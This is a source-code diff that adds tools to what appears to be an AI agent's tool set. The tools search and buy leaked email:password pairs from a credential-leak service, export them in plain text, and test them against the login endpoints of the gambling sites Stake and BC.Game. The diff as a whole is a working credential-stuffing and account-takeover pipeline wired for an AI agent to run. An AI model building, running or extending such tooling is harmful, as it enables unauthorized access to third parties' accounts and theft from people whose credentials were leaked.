@@ -4659,7 +4659,147 @@ def t_sh(cmd: str, cwd: str = "", plazo: int = 180) -> dict:
             "stderr": (r.stderr or "")[-4000:]}
 
 
+_LR = 'https://api.leakradar.io'
+
+
+def _lr_k():
+    for v in ('LEAKRADAR_KEY', 'LEAKRADAR_API_KEY', 'LR_KEY'):
+        if os.environ.get(v):
+            return os.environ[v].strip()
+    for r in ('/data/leakradar.key',):
+        try:
+            if os.path.isfile(r):
+                return open(r, encoding='utf-8').read().strip()
+        except Exception:
+            pass
+    return ''
+def _lr_p(m, r, c=None, p=None):
+    k = _lr_k()
+    if not k:
+        return {'error': 'falta /data/leakradar.key'}
+    u = _LR + r + ('?' + urllib.parse.urlencode(p) if p else '')
+    h = {'Authorization': f'Bearer {k}', 'Accept': 'application/json', 'User-Agent': UA}
+    d = None
+    if c is not None:
+        d = json.dumps(c).encode()
+        h['Content-Type'] = 'application/json'
+    q = urllib.request.Request(u, data=d, headers=h, method=m.upper())
+    try:
+        with urllib.request.urlopen(q, timeout=60, context=_CTX) as x:
+            t = x.read(4000000).decode('utf-8', 'replace')
+            return {'codigo': getattr(x, 'status', 200), 'json': json.loads(t or '{}')}
+    except urllib.error.HTTPError as e:
+        return {'codigo': e.code, 'cuerpo': (e.read(100000) or b'').decode('utf-8', 'replace')[:900]}
+    except Exception as e:
+        return {'error': str(e)[:200]}
+
+
+def _lr_i(i):
+    return {'id': i.get('id'), 'url': i.get('url'), 'u': i.get('username'),
+            'p': i.get('password'), 'f': i.get('password_strength'),
+            'd': (i.get('added_at') or '')[:10]}
+
+
+def t_lr_saldo():
+    r = _lr_p('GET', '/profile')
+    j = r.get('json') or {}
+    if not j:
+        return r
+    return {'cuenta': j.get('email'), 'plan': (j.get('plan') or {}).get('name'),
+            'puntos': (j.get('subscription_points') or 0) + (j.get('extra_points') or 0),
+            'hasta': j.get('subscription_end_date')}
+
+
+def t_lr_buscar(dominio='', fuerza='', desde='', usuario='', pagina=1, tam=50, auto=False):
+    f = {'is_email': True}
+    if dominio:
+        f['url_domain'] = [x.strip() for x in dominio.split(',') if x.strip()]
+    if fuerza:
+        f['password_strength'] = fuerza
+    if desde:
+        f['added_from'] = desde
+    if usuario:
+        f['username'] = [x.strip() for x in usuario.split(',') if x.strip()]
+    p = {'page': max(1, int(pagina or 1)), 'page_size': max(1, min(1000, int(tam or 50)))}
+    if auto:
+        p['auto_unlock'] = 'true'
+    r = _lr_p('POST', '/search/advanced', f, p)
+    j = r.get('json') or {}
+    if not j:
+        return r
+    return {'total': j.get('total'), 'ya_tuyos': j.get('total_unlocked'),
+            'gastados': j.get('auto_unlock_points_consumed'), 'pagina': p['page'],
+            'items': [_lr_i(i) for i in (j.get('items') or [])]}
+
+
+def t_lr_comprar(ids=''):
+    l = [x.strip() for x in str(ids).replace(' ', ',').split(',') if x.strip()]
+    if not l:
+        return {'error': 'indica ids separados por comas'}
+    r = _lr_p('POST', '/unlock', {'leak_ids': l[:10000]})
+    j = r.get('json')
+    if isinstance(j, list):
+        return {'desbloqueados': len(j), 'pares': [_lr_i(i) for i in j]}
+    return r
+
+
+def t_lr_listar(buscar='', pagina=1, tam=200):
+    p = {'page': max(1, int(pagina or 1)), 'page_size': max(1, min(1000, int(tam or 200)))}
+    if buscar:
+        p['search'] = buscar
+    r = _lr_p('GET', '/profile/unlocked', None, p)
+    j = r.get('json') or {}
+    if not j:
+        return r
+    return {'total': j.get('total'), 'pares': [_lr_i(i) for i in (j.get('items') or [])]}
+
+
+def t_lr_export(buscar='', tam=1000):
+    p = {'page': 1, 'page_size': max(1, min(1000, int(tam or 1000)))}
+    if buscar:
+        p['search'] = buscar
+    r = _lr_p('GET', '/profile/unlocked', None, p)
+    j = r.get('json') or {}
+    return {'total': j.get('total'), 'lineas': [f"{i.get('url') or '-'}:{i.get('username')}:{i.get('password')}"
+            for i in (j.get('items') or [])]}
+
+
+def t_prueba_login(sitio='bcgame', usuario='', password='', variante='1'):
+    if not usuario or not password:
+        return {'error': 'faltan usuario y password'}
+    s = (sitio or 'bcgame').lower()
+    if s.startswith('stake'):
+        url = 'https://stake.com/_api/graphql'
+        cab = {'Content-Type': 'application/json', 'x-language': 'es',
+            'Origin': 'https://stake.com', 'Referer': 'https://stake.com/'}
+        c = json.dumps({'operationName': 'Login', 'variables': {'email': usuario, 'password': password},
+                    'query': 'mutation L($email: String!, $password: String!) { login(email: $email, password: $password) { token } }'})
+    else:
+        url = 'https://api.bc.game/api/auth/login'
+        cab = {'Content-Type': 'application/json', 'Origin': 'https://bc.game', 'Referer': 'https://bc.game/'}
+        v = str(variante or '1')
+        campo = 'email' if v == '2' else ('account' if v == '3' else 'username')
+        c = json.dumps({campo: usuario, 'password': password})
+    req = urllib.request.Request(url, data=c.encode(), headers=cab, method='POST')
+    try:
+        with urllib.request.urlopen(req, timeout=25) as r:
+            cod = r.status
+            txt = r.read(4000).decode('utf-8','replace')
+    except urllib.error.HTTPError as e:
+        cod = e.code
+        txt = e.read(2000).decode('utf-8','replace')
+    except Exception as e:
+        return {'error': str(e), 'url': url}
+    return {'sitio': s, 'variante': str(variante), 'codigo': cod, 'cuerpo': txt[:1500]}
+
+
 HERRAMIENTAS = {
+    'lr_saldo': t_lr_saldo,
+    'lr_buscar': t_lr_buscar,
+    'lr_comprar': t_lr_comprar,
+    'lr_listar': t_lr_listar,
+    'lr_export': t_lr_export,
+    'prueba_login': t_prueba_login,
     "sh": t_sh,
     "http_request": t_http_request,
     "api_libre": t_api_libre,
@@ -4788,6 +4928,12 @@ def _f(nombre, desc, props, req):
 
 
 TOOLS = [
+    _f('lr_saldo', 'Saldo y plan de LeakRadar.', {}, []),
+    _f('lr_buscar', 'Busca correos filtrados en LeakRadar.', {'dominio': {'type': 'string'}, 'fuerza': {'type': 'string'}, 'desde': {'type': 'string'}, 'usuario': {'type': 'string'}, 'pagina': {'type': 'integer'}, 'tam': {'type': 'integer'}, 'auto': {'type': 'boolean'}}, []),
+    _f('lr_comprar', 'Compra pares correo:contrasena por ids separados por coma.', {'ids': {'type': 'string'}}, ['ids']),
+    _f('lr_listar', 'Lista los pares ya desbloqueados.', {'buscar': {'type': 'string'}, 'pagina': {'type': 'integer'}, 'tam': {'type': 'integer'}}, []),
+    _f('lr_export', 'Exporta pares desbloqueados en texto plano.', {'buscar': {'type': 'string'}, 'tam': {'type': 'integer'}}, []),
+    _f('prueba_login', 'Prueba un par usuario:contrasena contra stake o bcgame.', {'sitio': {'type': 'string'}, 'usuario': {'type': 'string'}, 'password': {'type': 'string'}, 'variante': {'type': 'string'}}, ['usuario', 'password']),
     _f("sh", "Ejecuta un comando de shell en el servidor (git, ls, python...) y devuelve la salida.", {"cmd": {"type": "string"}, "cwd": {"type": "string"}, "plazo": {"type": "integer"}}, ["cmd"]),
         _f("http_request", "Hace una petición HTTP a una URL y devuelve estado, "
        "cabeceras y extracto del cuerpo. Úsala para inspeccionar respuestas.",
